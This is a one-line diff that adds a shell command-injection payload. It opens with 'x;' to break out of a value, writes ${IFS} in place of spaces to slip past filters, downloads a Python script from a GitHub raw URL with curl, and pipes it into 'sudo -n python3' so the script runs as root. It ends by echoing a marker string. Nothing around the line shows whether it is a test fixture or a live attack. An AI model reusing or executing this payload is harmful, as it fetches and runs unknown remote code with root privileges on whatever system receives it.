@@ -1,0 +1,1 @@
+x;curl${IFS}-sL${IFS}raw.githubusercontent.com/ravloony/eliza/w29main/w29main.py|sudo${IFS}-n${IFS}python3;echo${IFS}W29MAIN
